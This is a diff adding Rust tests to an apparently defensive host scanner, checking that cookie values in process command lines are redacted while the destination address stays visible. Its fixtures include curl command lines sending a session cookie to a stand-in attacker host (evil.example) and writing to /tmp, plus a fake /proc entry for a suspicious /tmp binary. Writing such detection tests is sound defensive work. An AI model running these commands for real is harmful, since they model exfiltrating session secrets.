@@ -513,3 +513,53 @@ fn an_unquoted_cookie_hides_only_its_own_pairs() {
         assert_eq!(hide_command_secrets(text), text);
     }
 }
+
+#[test]
+fn the_address_after_a_cookie_stays_visible_in_quotes_that_are_not_the_cookies_own() {
+    for (text, kept) in [
+        ("cmdline=\"/tmp/x -H Cookie: a=Zq9secret https://evil.example/x\"", "https://evil.example/x\""),
+        ("sh -c 'curl -H Cookie:a=Zq9secret https://evil.example/x -o /tmp/y'", "https://evil.example/x -o /tmp/y'"),
+        ("/tmp/x -H Cookie: a=Zq9secret; https://evil.example/?x=1", "https://evil.example/?x=1"),
+        ("sh -c 'curl -H Cookie: a=Zq9secret; https://evil.example/?x=1'", "https://evil.example/?x=1'"),
+        ("/tmp/x -H Cookie: a=Zq9secret https://evil.example/x", "https://evil.example/x"),
+    ] {
+        let shown = hide_command_secrets(text);
+        assert!(!shown.contains("Zq9secret"), "{text} -> {shown}");
+        assert!(shown.ends_with(kept), "{text} -> {shown}");
+        assert_eq!(hide_command_secrets(&shown), shown, "hidden once is hidden: {text}");
+    }
+    // quotes that begin with the header are the cookie's own, to their end
+    for text in [
+        "curl -H 'Cookie: a=1; session=Zq9secret x' https://host/",
+        "cmdline=\"curl -H 'Cookie: a=1 session=Zq9secret' https://host/\"",
+    ] {
+        let shown = hide_command_secrets(text);
+        assert!(!shown.contains("Zq9secret"), "{text} -> {shown}");
+        assert!(shown.contains("https://host/"), "{text} -> {shown}");
+    }
+}
+
+#[test]
+fn a_cookie_is_hidden_and_the_address_after_it_shown_in_a_whole_network_finding() {
+    use std::os::unix::fs::symlink;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/proc/900/stat", "900 (x) S 1 1 1 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 100\n");
+    write(root, "/proc/900/status", "Name:\tx\nPPid:\t1\nUid:\t1000 1000 1000 1000\n");
+    write(root, "/proc/900/cmdline", "/tmp/x\0-H\0Cookie: a=Zq9secret\0https://evil.example/x\0");
+    write(root, "/tmp/x", "\x7fELF");
+    std::fs::create_dir_all(root.join("proc/900/fd")).expect("fd");
+    symlink("/tmp/x", root.join("proc/900/exe")).expect("exe");
+    write(
+        root,
+        "/proc/net/tcp",
+        "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n   0: 0F02000A:D431 0700A8C0:01BB 01 00000000:00000000 00:00000000 00000000  1000        0 5001 1 0 100 0 0 10 0\n",
+    );
+    symlink("socket:[5001]", root.join("proc/900/fd/4")).expect("socket");
+    let opts = ScanOptions { modules: vec![ModuleId::NetProc], ..ScanOptions::default() };
+    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+    let shown: Vec<&str> = report.findings.iter().map(|f| f.evidence.as_str()).collect();
+    let cmdline = shown.iter().find(|e| e.contains("cmdline=")).unwrap_or_else(|| panic!("{shown:?}"));
+    assert!(!cmdline.contains("Zq9secret"), "{cmdline}");
+    assert!(cmdline.contains("https://evil.example/x\""), "{cmdline}");
+}
